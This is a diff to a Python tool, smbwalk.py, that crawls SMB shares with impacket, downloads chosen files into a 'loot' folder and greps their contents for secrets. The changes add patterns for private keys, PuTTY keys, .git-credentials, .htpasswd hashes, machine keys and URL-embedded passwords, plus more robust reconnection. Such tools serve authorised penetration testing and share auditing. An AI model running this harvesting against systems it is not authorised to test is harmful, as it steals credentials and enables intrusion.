@@ -16,7 +16,7 @@ round trips per folder. Results are written as they arrive.
   smbwalk.py HOST --grep                        read text files, flag secrets
   smbwalk.py HOST --grep passw                  read text files, find a word
 """
-import argparse, datetime, getpass, html, json, os, re, shutil, socket, struct, sys, time
+import argparse, datetime, getpass, html, json, os, re, shutil, socket, struct, sys, time, urllib.parse
 from collections import Counter, deque
 
 from impacket.smb3 import AES, SessionError as Smb3Error
@@ -55,11 +55,16 @@ INTERESTING = [(label, re.compile(rx, re.I)) for label, rx in [
 ]]
 
 # --grep: only text-ish files, and only small ones (contents are read, not just names).
-GREPPABLE = re.compile(r"\.(config|xml|ini|conf|cnf|json|ya?ml|txt|log|ps1|psm1|bat|cmd|vbs|sh|sql|cs|php|aspx?|asax|env|properties|reg|rdp|inf|csv)$", re.I)
+GREPPABLE = re.compile(r"(\.(config|xml|ini|conf|cnf|json|ya?ml|txt|log|ps1|psm1|bat|cmd|vbs|sh|sql|cs|php|aspx?|asax|env|properties|reg|rdp|inf|csv|eml"
+                       r"|pem|key|ppk|ovpn|gpg|pgp|git-credentials|htpasswd)|\\id_(rsa|dsa|ecdsa|ed25519))$", re.I)
+# web.config.bak is read, and searched, as the web.config it is a copy of.
+BACKUP_SUFFIX = re.compile(r"(\.(bak|old|orig|save|\d+)|~)+$", re.I)
 GREP_MAX = 2_000_000
+# Text that is not UTF-8 or UTF-16 is read in this Windows code page (cp1253 for Greek, cp1251 for Cyrillic).
+ANSI = "cp1252"
 # Built-in patterns used when --grep is given no word of its own. First match names the line.
 SECRETS = [(name, re.compile(rx, re.I)) for name, rx in [
-    ("private key", r"-----BEGIN [A-Z ]*PRIVATE KEY-----"),
+    ("private key", r"-----BEGIN [A-Z ]*PRIVATE KEY( BLOCK)?-----|^PuTTY-User-Key-File-\d"),
     ("GPP cpassword", r"cpassword\s*="),
     ("password", r"(password|passwd|pwd)(\s*[=:>]|[\"']\s*[=:]|[\"']\s+value\s*=)"),
     ("connection string", r"(connectionstring|data source=|server=.*(uid|user id)=)"),
@@ -67,10 +72,13 @@ SECRETS = [(name, re.compile(rx, re.I)) for name, rx in [
 ]]
 # What sits between a name and its value: name=  "name": '  'name' =>  <name>  key="name" value=
 ASSIGN = r"(?:[\"']?\s*[=:]{1,2}>?\s*|\s*>\s*(?:<value>\s*)?|[\"']\s+value\s*=\s*)"
-SECRET_KEY = re.compile(r"(?<!</)(?<!\w)(\w*(?:password|passwd|pwd|api[_-]?key|secret|access[_-]?token|bearer))" + ASSIGN, re.I)
+SECRET_KEY = re.compile(r"(?<!</)(?<!\w)(\w*(?:password|passwd|pwd|api[_-]?key|secret|access[_-]?token|bearer|validationkey|decryptionkey))" + ASSIGN, re.I)
 USER_KEY = re.compile(r"(?<!</)(?<!\w)(?:uid|\w*(?:user[ _]?id|user[ _]?name|user|login))" + ASSIGN, re.I)
+# Secrets with no name in front: https://user:pass@host (.git-credentials), and user:$hash (.htpasswd).
+URL_LOGIN = re.compile(r"\w://([^\s:/@\"'<>]*):([^\s/\"'<>]+)@")
+HASH_LINE = re.compile(r"^([^\s:#]+):(\$(?:apr1|1|2[abxy]?|5|6|y)\$[^\s:]+|\{SHA\}[^\s:]+)")
 # Values that are not a secret: blank, masked, a placeholder, or a word from the docs.
-NO_VALUE = re.compile(r"(true|false|null|none|nil|string|hashed|encrypted|clear(text)?|[*x.\-_#?]+|\$?[{(\[].*)?", re.I)
+NO_VALUE = re.compile(r"(true|false|null|none|nil|string|hashed|encrypted|clear(text)?|autogenerate(,\s*isolateapps)?|%s|[*x.\-_#?]+|\$?[{(\[].*)?", re.I)
 VARIABLE = re.compile(r"[@$]\w+|%\w+%")
 SCRIPT = re.compile(r"\.(sql|cs|php|aspx?|asax|ps1|psm1|vbs|sh|bat|cmd)$", re.I)      # may hold variables
 CODE = re.compile(r"\.(sql|cs|php|aspx?|asax|ps1|psm1|vbs)$", re.I)     # unquoted means an expression
@@ -78,6 +86,9 @@ MARKUP = re.compile(r"\.(config|xml|aspx?)$", re.I)                     # & is w
 OPEN_TAG = re.compile(r"<\w*password>\s*$", re.I)
 # A real password database is a few KB at least; a 20-byte one is a plant.
 FAKE_UNDER = {"password store": 200}
+# The summary lists this many files per category, except for those always listed in full.
+SHOW = 10
+SHOW_ALL = {"password store", "key / cert", "windows creds", "app config"}
 
 
 def clean(text):
@@ -109,11 +120,26 @@ def looks_fake(label, size):
     return size < FAKE_UNDER.get(label, 0)
 
 
+def decode_line(buf):
+    try:
+        return buf.decode("utf-8-sig")
+    except UnicodeDecodeError:
+        return buf.decode(ANSI, "replace")
+
+
 def decode(buf):
-    """Config files on Windows are UTF-8 or UTF-16; guess so line search works."""
+    """Text files on Windows are UTF-8, UTF-16 or ANSI; guess, so no character of a password is lost."""
     if buf[:2] in (b"\xff\xfe", b"\xfe\xff") or b"\x00" in buf[:32]:
         return buf.decode("utf-16", "replace")
-    return buf.decode("utf-8", "replace")
+    try:
+        return buf.decode("utf-8-sig")
+    except UnicodeDecodeError:      # logs can mix encodings, so decide line by line
+        return "".join(map(decode_line, buf.splitlines(keepends=True)))
+
+
+def plain(path):
+    """The path without a backup suffix: web.config.bak -> web.config"""
+    return BACKUP_SUFFIX.sub("", path)
 
 
 def parse_entries(buf):
@@ -131,6 +157,24 @@ def parse_entries(buf):
 
 class LoginRejected(Exception):
     pass
+
+
+class LocalError(Exception):
+    """Something failed on this machine, such as a full disk. Reconnecting will not help."""
+
+
+def local(fn, *args, **kwargs):
+    try:
+        return fn(*args, **kwargs)
+    except Exception as e:
+        raise LocalError(clean(str(e)) or type(e).__name__) from e
+
+
+def dropped(e):
+    """Did a file read fail because the connection or session is gone, not because of the file?"""
+    if isinstance(e, SessionError):
+        return e.getErrorCode() in SESSION_LOST
+    return not isinstance(e, LocalError)
 
 
 class Folder:
@@ -237,6 +281,8 @@ class Walker:
             try:
                 self.tree(f.share)
             except Smb3Error as e:
+                if e.get_error_code() in SESSION_LOST:
+                    raise ConnectionError(f"session lost ({e.get_error_code():#x})") from None
                 f.error = STATUS.get(e.get_error_code(), hex(e.get_error_code()))
                 self.finish(f)
                 continue
@@ -253,7 +299,7 @@ class Walker:
             # Junctions such as "Application Data" can loop, so do not follow them.
             if attrs & DIRECTORY and not attrs & REPARSE:
                 self.todo.append(Folder(f.share, f.path + "\\" + name))
-        self.on_folder(f)
+        local(self.on_folder, f)
         self.losses = 0
 
     def recv(self):
@@ -305,6 +351,8 @@ class Walker:
                 self.pump()
                 if self.inflight:
                     self.handle()
+            except LocalError:
+                raise           # results are not being saved: stop, and say so
             except Exception as e:
                 self.recover(e)
 
@@ -323,11 +371,15 @@ class Walker:
                 continue
             print(f"\n[!] skipping {clean(f.share + f.path)}: it keeps killing the connection", file=sys.stderr)
             f.error = "CONNECTION_LOST"
-            self.on_folder(f)
+            local(self.on_folder, f)
         if not (self.todo or self.suspects):
             return
         if self.losses >= MAX_LOSSES:
             raise ConnectionError(f"{self.losses} lost connections in a row, last: {clean(str(e)) or type(e).__name__}")
+        self.reconnect(e)
+
+    def reconnect(self, e):
+        """Log in again after error e, with a few tries in case the server needs a moment."""
         for attempt in range(1, 6):
             print(f"\n[!] {clean(str(e)) or type(e).__name__}: reconnecting ({attempt}/5)", file=sys.stderr)
             try:
@@ -343,25 +395,44 @@ class Walker:
 
 
 def download(walker, files, outdir, max_size):
-    walker.connect()
-    for share, path, size in files:
-        if size > max_size:
-            print(f"    skip  {clean(share + path)} ({human(size)} is over --max-size)")
-            continue
-        parts = [re.sub(r"[/\x00]", "_", p) for p in path.split("\\") if p not in ("", ".", "..")]
-        dest = os.path.join(outdir, share.replace("/", "_"), *parts)
-        os.makedirs(os.path.dirname(dest), exist_ok=True)
-        try:
-            with open(dest + ".part", "wb") as fh:
-                walker.conn.getFile(share, path, fh.write)
-            os.replace(dest + ".part", dest)
-            print(f"    saved {clean(dest)} ({human(size)})")
-        except Exception as e:
-            if os.path.exists(dest + ".part"):
-                os.remove(dest + ".part")
-            print(f"    FAIL  {clean(share + path)}: {clean(str(e))[:100]}")
-            if not isinstance(e, SessionError):
-                walker.connect()
+    """Save files under outdir -> "" or the reason it stopped early. Raises only LoginRejected."""
+    done = 0
+    try:
+        walker.connect()
+        for share, path, size in files:
+            if size > max_size:
+                print(f"    skip  {clean(share + path)} ({human(size)} is over --max-size)")
+                done += 1
+                continue
+            # Share and file names come from the target: none may lead out of outdir.
+            parts = ["_" if p in (".", "..") else re.sub(r"[/:\x00]", "_", p)
+                     for p in (share + path).split("\\") if p]
+            dest = os.path.join(outdir, *parts)
+            part = dest + ".part"
+            try:
+                local(os.makedirs, os.path.dirname(dest), exist_ok=True)
+                fh = local(open, part, "wb")
+                try:
+                    walker.conn.getFile(share, path, lambda data: local(fh.write, data))
+                finally:
+                    local(fh.close)
+                local(os.replace, part, dest)
+                print(f"    saved {clean(dest)} ({human(size)})")
+            except Exception as e:
+                print(f"    FAIL  {clean(share + path)}: {clean(str(e))[:100]}")
+                if dropped(e):
+                    walker.reconnect(e)
+            finally:
+                if os.path.exists(part):
+                    os.remove(part)
+            done += 1
+    except KeyboardInterrupt:
+        return f"interrupted, {done} of {len(files)} files tried"
+    except LoginRejected:
+        raise
+    except Exception as e:
+        return f"{clean(str(e)) or type(e).__name__}, {done} of {len(files)} files tried"
+    return ""
 
 
 def assigned(line, m):
@@ -386,16 +457,23 @@ def credentials(path, line):
             continue
         key = m[1].lower()
         label = ("GPP cpassword" if key == "cpassword" else
+                 "machine key" if key.endswith(("validationkey", "decryptionkey")) else
                  "password" if key.endswith(("password", "passwd", "pwd")) else "api key / token")
         near = USER_KEY.finditer(line, max(0, m.start() - 300), m.end() + 300)
         user = min(near, key=lambda u: abs(u.start() - m.start()), default=None)
-        user = assigned(line, user)[0] if user else ""
+        user = assigned(line, user)[0] if user and label != "machine key" else ""
         yield label, user, value, (m.start(), m.end() + len(value))
+    for m in URL_LOGIN.finditer(line):
+        if not (NO_VALUE.fullmatch(m[2]) or VARIABLE.fullmatch(m[2])):
+            # Written percent-encoded in a URL: p%40ss is the password p@ss.
+            yield "password in URL", urllib.parse.unquote(m[1]), urllib.parse.unquote(m[2]), m.span()
+    if m := HASH_LINE.match(line):
+        yield "password hash", m[1], m[2], m.span()
 
 
 def matches(path, text, word):
     """Search one file -> (line number, label, user, secret, line, span). No secret = only a mention."""
-    lines = text.splitlines()
+    lines, path = text.splitlines(), plain(path)
     for n, line in enumerate(lines, 1):
         if word:
             if m := word.search(line):
@@ -452,7 +530,7 @@ def search(walker, targets, word, out, live):
                 walker.conn.getFile(share, path, buf.extend)
             except Exception as e:
                 unread.append(f"{where}\t{str(e) or type(e).__name__}")
-                if not isinstance(e, SessionError):
+                if dropped(e):
                     walker.connect()      # a dropped read is not the account's fault
                 continue
             done += 1
@@ -535,6 +613,8 @@ def main():
     ap.add_argument("--timeout", type=int, default=15)
     ap.add_argument("--port", type=int, default=445)
     a = ap.parse_args()
+    # A name the terminal's encoding cannot show is printed as \u escapes instead of stopping the run.
+    sys.stdout.reconfigure(errors="backslashreplace")
     a.hash = a.hash.split(":")[-1]
     if a.window < 1:
         ap.error("--window must be at least 1")
@@ -619,19 +699,23 @@ def main():
 
     os.makedirs(out, exist_ok=True)
     state, rejected = "complete", False
-    with open(f"{out}/files.tsv", "w") as listing, open(f"{out}/errors.tsv", "w") as log_err:
-        try:
+    try:        # around the files too: closing one on a full disk is an error as well
+        with open(f"{out}/files.tsv", "w", encoding="utf-8") as listing, \
+             open(f"{out}/errors.tsv", "w", encoding="utf-8") as log_err:
             w.walk(names)
-        except KeyboardInterrupt:
-            state = "INCOMPLETE (interrupted)"
-        except Exception as e:
-            rejected = isinstance(e, LoginRejected)
-            state = f"INCOMPLETE ({clean(str(e)) or type(e).__name__})"
+    except KeyboardInterrupt:
+        state = "INCOMPLETE (interrupted)"
+    except Exception as e:
+        rejected = isinstance(e, LoginRejected)
+        state = f"INCOMPLETE ({clean(str(e)) or type(e).__name__})"
     skipped = sum(e == "CONNECTION_LOST" for _, _, e in errors)
     if skipped and state == "complete":
         state = f"INCOMPLETE ({skipped} folder(s) skipped, they kill the connection)"
-    with open(f"{out}/{a.host}.json", "w") as fh:
-        json.dump(files, fh, indent=4, sort_keys=True)
+    try:
+        with open(f"{out}/{a.host}.json", "w") as fh:
+            json.dump(files, fh, indent=4, sort_keys=True)
+    except OSError as e:
+        state = f"INCOMPLETE ({clean(str(e))})"
     if live:
         print()
 
@@ -650,11 +734,12 @@ def main():
         found = sorted(h for h in hits if rx.search(h[1]))
         if found:
             print(f"\n[*] {label}: {len(found)}")
-            for s, p, size in found[:10]:
+            shown = found if label in SHOW_ALL else found[:SHOW]
+            for s, p, size in shown:
                 row = f"    {human(size):>9}  {clean(s + p)}"
                 print(paint(row + "   <- too small to be real", "33", live) if looks_fake(label, size) else row)
-            if len(found) > 10:
-                print(f"    ... {len(found) - 10} more, grep files.tsv")
+            if len(found) > len(shown):
+                print(f"    ... {len(found) - len(shown)} more, grep files.tsv")
     if want:
         chosen = [h for h in hits if want.search(f"\\{h[0]}{h[1]}")]
         print(f"\n[*] downloading {len(chosen)} file(s) matching {a.get!r}")
@@ -662,12 +747,14 @@ def main():
             print("    skipped: the login was rejected, not trying it again")
         elif chosen:
             try:
-                download(w, chosen, f"{out}/loot", a.max_size)
+                stopped = download(w, chosen, f"{out}/loot", a.max_size)
             except LoginRejected as e:
+                stopped, rejected = clean(str(e)), True
+            if stopped:
                 state = "INCOMPLETE"
-                print(f"[!] download stopped, {clean(str(e))}")
+                print(f"[!] download stopped: {stopped}")
     if a.grep is not None:
-        targets = [h for h in hits if GREPPABLE.search(h[1]) and h[2] <= GREP_MAX]
+        targets = [h for h in hits if GREPPABLE.search(plain(h[1])) and h[2] <= GREP_MAX]
         print(f"\n[*] grep for {repr(a.grep) if word else 'built-in secret patterns'} in {len(targets)} text file(s) up to {human(GREP_MAX)}"
               " (contents read over SMB, nothing saved to disk)")
         if targets and rejected:
